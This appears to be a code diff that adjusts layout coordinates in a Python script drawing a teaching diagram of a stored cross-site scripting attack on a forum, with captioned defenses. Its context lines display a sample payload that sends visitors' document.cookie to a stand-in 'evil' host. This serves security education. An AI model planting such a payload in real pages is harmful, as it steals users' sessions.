@@ -93,9 +93,9 @@ x = Fig(1100, 520, "Stored XSS: one malicious comment runs in every visitor's br
         "victim's browser runs the script in the site's origin, and it sends document.cookie to the attacker's server, who reuses "
         "the session. Defenses: context-aware output encoding, a Content Security Policy, and HttpOnly cookies.")
 x.icon("attacker", 90, 150, 80, "Attacker")
-x.rect(150, 60, 330, 40, "#1f2933", "#1f2933", 1, rx=6, step=1); x.text(315, 86, "<script>fetch('//evil/?c='+document.cookie)</script>", 11, "#8fd16a", "bold", step=1)
+x.rect(150, 60, 366, 40, "#1f2933", "#1f2933", 1, rx=6, step=1); x.text(315, 86, "<script>fetch('//evil/?c='+document.cookie)</script>", 11, "#8fd16a", "bold", step=1)
 x.arrow([(140, 150), (440, 150)], "POST comment", RED, step=1, size=13, width=2.6); x.badge(1, 150, 120, step=1, color=RED)
-x.icon("server", 500, 150, 80, "Forum", step=2); x.icon("database", 610, 110, 54, "comments", step=2); x.badge(2, 470, 96, step=2, color=RED)
+x.icon("server", 500, 150, 80, "Forum", step=2); x.icon("database", 610, 110, 54, "comments", step=2); x.badge(2, 516, 60, step=2, color=RED)
 for i, yy in enumerate([300, 380, 460]):
     x.icon("user-laptop", 760, yy, 60, step=3)
     x.arrow([(545, 175), (722, yy)], None, ORANGE, step=3, width=1.8)
